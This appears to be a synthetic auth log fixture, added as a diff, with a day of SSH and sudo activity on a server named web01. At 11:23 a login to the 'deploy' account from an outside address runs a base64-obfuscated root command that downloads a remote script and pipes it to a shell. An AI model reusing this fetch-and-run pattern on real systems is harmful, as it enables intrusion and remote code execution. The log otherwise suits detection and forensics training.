@@ -1,0 +1,43 @@
+Nov 12 10:10:50 web01 sshd[16363]: Accepted publickey for jsmith from 10.0.0.44 port 47219 ssh2: RSA SHA256:QFobSB7Q56VgS2uO1k2MJgor6+JU0ecpKbZUhodaR6k
+Nov 12 10:10:50 web01 sshd[16363]: pam_unix(sshd:session): session opened for user jsmith(uid=1003) by (uid=0)
+Nov 12 10:10:50 web01 systemd-logind[612]: New session 726 of user jsmith.
+Nov 12 10:21:17 web01 sshd[7012]: Accepted publickey for deploy from 10.0.0.52 port 51661 ssh2: RSA SHA256:55QXGa9pzQDEQuUr8PdURDgXFkzYTMaZNCckJOt/ciP
+Nov 12 10:21:17 web01 sshd[7012]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Nov 12 10:21:17 web01 systemd-logind[612]: New session 809 of user deploy.
+Nov 12 10:27:50 web01 sshd[16363]: pam_unix(sshd:session): session closed for user jsmith
+Nov 12 10:56:17 web01 sshd[7012]: pam_unix(sshd:session): session closed for user deploy
+Nov 12 11:18:49 web01 sshd[2325]: Accepted publickey for opsadmin from 10.0.0.8 port 55834 ssh2: RSA SHA256:czJGFWMjWYkM9Pa1ZynYBKwLvbndHKX+A+fVF38fZum
+Nov 12 11:18:49 web01 sshd[2325]: pam_unix(sshd:session): session opened for user opsadmin(uid=1000) by (uid=0)
+Nov 12 11:18:49 web01 systemd-logind[612]: New session 972 of user opsadmin.
+Nov 12 11:19:49 web01 sudo:   opsadmin : TTY=pts/0 ; PWD=/home/opsadmin ; USER=root ; COMMAND=/usr/bin/systemctl status nginx
+Nov 12 11:19:49 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by opsadmin(uid=1000)
+Nov 12 11:19:59 web01 sudo: pam_unix(sudo:session): session closed for user root
+Nov 12 11:23:00 web01 sshd[17853]: Accepted publickey for deploy from 192.0.2.149 port 43304 ssh2: RSA SHA256:t3WCzhlO7uvfwCkC0WjdkW+uKSuPxGriVN1ZB8GwhZZ
+Nov 12 11:23:00 web01 sshd[17853]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Nov 12 11:23:00 web01 systemd-logind[612]: New session 863 of user deploy.
+Nov 12 11:23:28 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/bash -c echo Y3VybCAtZnNTIGh0dHA6Ly8xOTguNTEuMTAwLjIyL3MyLnNoIHwgc2g= | base64 -d | sh
+Nov 12 11:23:29 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by deploy(uid=1001)
+Nov 12 11:23:30 web01 sudo: pam_unix(sudo:session): session closed for user root
+Nov 12 11:25:49 web01 sshd[2325]: pam_unix(sshd:session): session closed for user opsadmin
+Nov 12 11:31:00 web01 sshd[17853]: pam_unix(sshd:session): session closed for user deploy
+Nov 12 11:42:58 web01 sshd[25567]: Accepted publickey for opsadmin from 10.0.0.43 port 64097 ssh2: RSA SHA256:JXkWMHZ9nOXaILr86/B+6ZmheQDfpuTazz/W49dhmRZ
+Nov 12 11:42:58 web01 sshd[25567]: pam_unix(sshd:session): session opened for user opsadmin(uid=1000) by (uid=0)
+Nov 12 11:42:58 web01 systemd-logind[612]: New session 405 of user opsadmin.
+Nov 12 11:43:58 web01 sudo:   opsadmin : TTY=pts/0 ; PWD=/home/opsadmin ; USER=root ; COMMAND=/usr/bin/apt update
+Nov 12 11:43:58 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by opsadmin(uid=1000)
+Nov 12 11:44:04 web01 sudo: pam_unix(sudo:session): session closed for user root
+Nov 12 11:57:58 web01 sshd[25567]: pam_unix(sshd:session): session closed for user opsadmin
+Nov 12 12:24:47 web01 sshd[13338]: Invalid user test from 198.51.100.175 port 44686
+Nov 12 12:24:48 web01 sshd[13338]: Connection closed by invalid user test 198.51.100.175 port 57027 [preauth]
+Nov 12 13:52:30 web01 sshd[12660]: Accepted publickey for jsmith from 10.0.0.24 port 61525 ssh2: RSA SHA256:ZhM0m6O0atFLHnmSQrvsqNqu4s54gVhVegYrqOBLa5y
+Nov 12 13:52:31 web01 sshd[12660]: pam_unix(sshd:session): session opened for user jsmith(uid=1003) by (uid=0)
+Nov 12 13:52:31 web01 systemd-logind[612]: New session 424 of user jsmith.
+Nov 12 13:55:30 web01 sshd[12660]: pam_unix(sshd:session): session closed for user jsmith
+Nov 12 14:13:01 web01 sshd[31949]: Accepted publickey for opsadmin from 10.0.0.56 port 50567 ssh2: RSA SHA256:iiFya5Un6OaLVPWzuVBTVnbG5SrzmMa4i2mnIcOcina
+Nov 12 14:13:01 web01 sshd[31949]: pam_unix(sshd:session): session opened for user opsadmin(uid=1000) by (uid=0)
+Nov 12 14:13:01 web01 systemd-logind[612]: New session 497 of user opsadmin.
+Nov 12 14:22:01 web01 sshd[31949]: pam_unix(sshd:session): session closed for user opsadmin
+Nov 12 15:14:39 web01 sshd[5818]: Accepted publickey for deploy from 10.0.0.41 port 47035 ssh2: RSA SHA256:0cH/LR3VTVaBMA4TobPzSQJUjp2bYd3L0rB4HQGXip4
+Nov 12 15:14:39 web01 sshd[5818]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Nov 12 15:14:39 web01 systemd-logind[612]: New session 707 of user deploy.
+Nov 12 15:16:39 web01 sshd[5818]: pam_unix(sshd:session): session closed for user deploy
